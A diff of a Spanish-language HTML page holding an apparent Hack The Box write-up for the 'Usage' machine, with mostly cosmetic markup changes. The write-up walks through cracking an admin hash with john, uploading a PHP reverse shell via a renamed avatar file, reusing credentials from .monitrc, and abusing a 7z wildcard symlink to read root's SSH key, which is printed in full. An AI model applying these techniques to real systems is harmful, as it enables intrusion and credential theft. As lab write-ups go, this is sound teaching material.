 </span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">string</span>
 </span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">os</span>
 </span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">re</span>
@@ -426,7 +466,7 @@
 </span></span><span style="display:flex;"><span>        print(box)
 </span></span><span style="display:flex;"><span>        <span style="color:#ff7b72">break</span>
 </span></span></code></pre></div><p>Obtenemos el usuario <code>admin</code> y el siguiente hash <code>$2y$10$ohq2kLpBH/ri.P5wR0P3UOmc24Ydvl9DA9H1S6ooOMgH5xVfUPrL2</code></p>
-<img src="/images/Pasted image 20260128012953.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Obtener CSRF" width="852" height="320" loading="lazy" decoding="async" src="/images/Pasted image 20260128012953.png" style="width:100%; height:auto; display:block; margin:auto;">
 <h1 id="crackeando-hash">
   Crackeando hash
   <a class="heading-link" href="#crackeando-hash">
@@ -435,13 +475,13 @@
   </a>
 </h1>
 <p>El hash obtenido lo guardamos en un archivo llamado <code>hash.txt</code>, y utilizamos <code>john</code> para crackearlo, de la siguiente forma</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>john --wordlist<span style="color:#ff7b72;font-weight:bold">=</span>/usr/share/wordlists/rockyou.txt hash.txt
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>john --wordlist<span style="color:#ff7b72;font-weight:bold">=</span>/usr/share/wordlists/rockyou.txt hash.txt
 </span></span></code></pre></div><p>y obtenemos la contraseña <code>whatever1</code></p>
-<img src="/images/Pasted image 20260128013359.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Crackeando hash" width="772" height="199" loading="lazy" decoding="async" src="/images/Pasted image 20260128013359.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Ahora probaremos entrar con las credenciales en el subdominio <code>admin.usage.htb</code></p>
-<img src="/images/Pasted image 20260128013529.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Crackeando hash" width="510" height="362" loading="lazy" decoding="async" src="/images/Pasted image 20260128013529.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>y entramos exitosamente como <code>Administrator</code></p>
-<img src="/images/Pasted image 20260128013549.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Crackeando hash" width="1882" height="700" loading="lazy" decoding="async" src="/images/Pasted image 20260128013549.png" style="width:100%; height:auto; display:block; margin:auto;">
 <h1 id="explotando-file-upload">
   Explotando File upload
   <a class="heading-link" href="#explotando-file-upload">
@@ -450,19 +490,19 @@
   </a>
 </h1>
 <p>Si buscamos por vulnerabilidades de <code>laravel 10.18.0</code> encontramos algunas menciones de subida arbitraria de archivos que permiten ejecución de comandos</p>
-<img src="/images/Pasted image 20260128013750.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Explotando File upload" width="754" height="303" loading="lazy" decoding="async" src="/images/Pasted image 20260128013750.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Viendo la página de <code>laravel</code>, encontramos que podemos subir una imagen como <code>avatar</code></p>
-<img src="/images/Pasted image 20260128013927.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Explotando File upload" width="1394" height="313" loading="lazy" decoding="async" src="/images/Pasted image 20260128013927.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Por tanto probamos subir una imagen cualquiera</p>
 <p>y vemos que nos permite subir imágenes, y tenemos la ruta en donde se suben, que es <code>/uploads/images/foto.jpg</code></p>
-<img src="/images/Pasted image 20260128014102.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Explotando File upload" width="1273" height="579" loading="lazy" decoding="async" src="/images/Pasted image 20260128014102.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Probaremos interceptar la petición, y enviar un archivo <code>.PHP</code> que nos envíe una <code>reverse shell</code></p>
 <p>Enviamos la petición editando el nombre, poniendo <code>shell.jpg.php</code>, y mandando el contenido de la <code>reverse shell</code> en <code>PHP</code></p>
-<img src="/images/Pasted image 20260128014813.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Explotando File upload" width="1256" height="634" loading="lazy" decoding="async" src="/images/Pasted image 20260128014813.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Vemos que nuestro script se subió de manera correcta</p>
-<img src="/images/Pasted image 20260128014627.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Explotando File upload" width="658" height="467" loading="lazy" decoding="async" src="/images/Pasted image 20260128014627.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Ahora si nos ponemos en escucha con <code>netcat</code>, y vamos hacia la ruta <code>/uploads/images/shell1.jpg.php</code>, obtendremos la consola interactiva</p>
-<img src="/images/Pasted image 20260128015106.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Explotando File upload" width="867" height="169" loading="lazy" decoding="async" src="/images/Pasted image 20260128015106.png" style="width:100%; height:auto; display:block; margin:auto;">
 <h1 id="movimiento-lateral">
   Movimiento lateral
   <a class="heading-link" href="#movimiento-lateral">
@@ -471,19 +511,19 @@
   </a>
 </h1>
 <p>Una vez en la máquina víctima, vemos que somos el usuario <code>dash</code></p>
-<img src="/images/Pasted image 20260128015204.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Movimiento lateral" width="405" height="89" loading="lazy" decoding="async" src="/images/Pasted image 20260128015204.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Además sabemos que existe el usuario <code>xander</code>, ya que tiene directorio en <code>/home</code> y usa <code>bash</code></p>
-<img src="/images/Pasted image 20260128015256.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Movimiento lateral" width="395" height="108" loading="lazy" decoding="async" src="/images/Pasted image 20260128015256.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Si vamos al <code>home</code> de nuestro usuario actual, encontramos la <code>user.txt</code></p>
-<img src="/images/Pasted image 20260128015337.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Movimiento lateral" width="280" height="137" loading="lazy" decoding="async" src="/images/Pasted image 20260128015337.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>También encontramos un archivo inusual, el archivo <code>.monitrc</code>, el cual tenemos permiso de lectura</p>
-<img src="/images/Pasted image 20260128015412.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Movimiento lateral" width="556" height="280" loading="lazy" decoding="async" src="/images/Pasted image 20260128015412.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Procedemos a leerlo, y encontramos unas credenciales <code>admin:3nc0d3d_pa$$w0rd</code></p>
-<img src="/images/Pasted image 20260128015642.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Movimiento lateral" width="538" height="457" loading="lazy" decoding="async" src="/images/Pasted image 20260128015642.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Probamos a utilizar la contraseña, y el usuario <code>xander</code> para conectarnos por <code>SSH</code></p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh xander@usage.htb
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh xander@usage.htb
 </span></span></code></pre></div><p>y nos conectamos a la máquina víctima como este nuevo usuario</p>
-<img src="/images/Pasted image 20260128015806.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Movimiento lateral" width="557" height="551" loading="lazy" decoding="async" src="/images/Pasted image 20260128015806.png" style="width:100%; height:auto; display:block; margin:auto;">
 <h1 id="escalada-de-privilegios">
   Escalada de privilegios
   <a class="heading-link" href="#escalada-de-privilegios">
@@ -492,19 +532,19 @@
   </a>
 </h1>
 <p>Para escalar privilegios, vemos los permisos de sudoers que tiene este nuevo usuario, y vemos que tiene permiso para ejecutar el binario <code>/usr/bin/usage_management</code> sin la necesidad de proporcionar contraseña</p>
-<img src="/images/Pasted image 20260128015857.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Escalada de privilegios" width="1033" height="118" loading="lazy" decoding="async" src="/images/Pasted image 20260128015857.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Si le hacemos un <code>strings</code> al binario, podemos ver algunas cosas que realiza</p>
 <p>Vemos que se mueve hacia la ruta <code>/var/www/html</code>, y posteriormente utiliza <code>7za</code> para comprimir todo lo que se encuentra ahí</p>
-<img src="/images/Pasted image 20260128015958.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Escalada de privilegios" width="507" height="536" loading="lazy" decoding="async" src="/images/Pasted image 20260128015958.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Buscando por formas de explotar <code>wildcards</code>, encontramos una forma para hacerlo con <code>7z</code></p>
-<img src="/images/Pasted image 20260128020136.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Escalada de privilegios" width="839" height="396" loading="lazy" decoding="async" src="/images/Pasted image 20260128020136.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Por tanto utilizaremos esto para leer el <code>id_rsa</code> del usuario root, y posteriormente conectarnos por <code>SSH</code> sin proporcionar contraseña</p>
 <p>Crearemos el archivo <code>@id_rsa</code> en el directorio <code>/var/www/html</code>, y generaremos un enlace simbólico hacía  <code>/root/.ssh/id_rsa</code></p>
-<img src="/images/Pasted image 20260128020356.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Escalada de privilegios" width="482" height="102" loading="lazy" decoding="async" src="/images/Pasted image 20260128020356.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Ahora utilizamos el binario como sudo, y le daremos a la opción 1, obteniendo el <code>id_rsa</code> de root</p>
-<img src="/images/Pasted image 20260128020830.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Escalada de privilegios" width="720" height="187" loading="lazy" decoding="async" src="/images/Pasted image 20260128020830.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Tratando el output obtenido, tenemos lo siguiente</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>-----BEGIN OPENSSH PRIVATE KEY-----
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>-----BEGIN OPENSSH PRIVATE KEY-----
 </span></span><span style="display:flex;"><span>b3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAAAMwAAAAtzc2gtZW
 </span></span><span style="display:flex;"><span>QyNTUxOQAAACC20mOr6LAHUMxon+edz07Q7B9rH01mXhQyxpqjIa6g3QAAAJAfwyJCH8Mi
 </span></span><span style="display:flex;"><span>QgAAAAtzc2gtZWQyNTUxOQAAACC20mOr6LAHUMxon+edz07Q7B9rH01mXhQyxpqjIa6g3Q
@@ -512,15 +552,27 @@
 </span></span><span style="display:flex;"><span><span style="color:#79c0ff">H2sfTWZeFDLGmqMhrqDdAAAACnJvb3RAdXNhZ2UBAgM</span><span style="color:#ff7b72;font-weight:bold">=</span>
 </span></span><span style="display:flex;"><span>-----END OPENSSH PRIVATE KEY-----
 </span></span></code></pre></div><p>Lo guardamos en local y le damos el permiso <code>chmod 600 id_rsa</code>, y para conectarnos utilizaremos el siguiente comando</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>root@usage.htb -i id_rsa
-</span></span></code></pre></div><img src="/images/Pasted image 20260128021020.png" style="width:100%; height:auto; display:block; margin:auto;">
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>root@usage.htb -i id_rsa
+</span></span></code></pre></div><img alt="Captura de Usage Machine: Escalada de privilegios" width="952" height="616" loading="lazy" decoding="async" src="/images/Pasted image 20260128021020.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>y nos conectamos como <code>root</code>, y obtenemos la <code>root.txt</code></p>
-<img src="/images/Pasted image 20260128021042.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Escalada de privilegios" width="444" height="91" loading="lazy" decoding="async" src="/images/Pasted image 20260128021042.png" style="width:100%; height:auto; display:block; margin:auto;">
 
       </div>
 
 
       <footer>
+        <nav class="prevnext" aria-label="Más writeups">
+    <a class="prevnext-link prev" href="/posts/timelapse/">
+      <span class="prevnext-label">Writeup anterior</span>
+      <span class="prevnext-name">Timelapse</span>
+      <span class="diff diff-easy">Easy</span>
+    </a>
+    <a class="prevnext-link next" href="/posts/magic/">
+      <span class="prevnext-label">Writeup siguiente</span>
+      <span class="prevnext-name">Magic</span>
+      <span class="diff diff-medium">Medium</span>
+    </a>
+  </nav>
         
 
 
@@ -546,7 +598,7 @@
       2025 -
     
     2026
-     CeleroRKX 
+     Celero0 
     ·
     
     Desarrollado por <a href="https://gohugo.io/" target="_blank" rel="noopener">Hugo</a> & <a href="https://github.com/luizdepra/hugo-coder/" target="_blank" rel="noopener">Coder</a>.
@@ -567,6 +619,11 @@
   
   
   <script src="/js/gestures.min.6cbd91590032e7f15addfe0af40403b55908afeef98fe1be098e196656366619.js" integrity="sha256-bL2RWQAy5/Fa3f4K9AQDtVkIr&#43;75j&#43;G&#43;CY4ZZlY2Zhk="></script>
+  
+  
+  
+  
+  <script src="/js/site.min.1cadb6b73ea2f690d4493d986e0cbdbd72f539549f182437dd312b4566794a33.js" integrity="sha256-HK22tz6i9pDUST2Ybgy9vXL1OVSfGCQ33TErRWZ5SjM="></script>
   
   
 
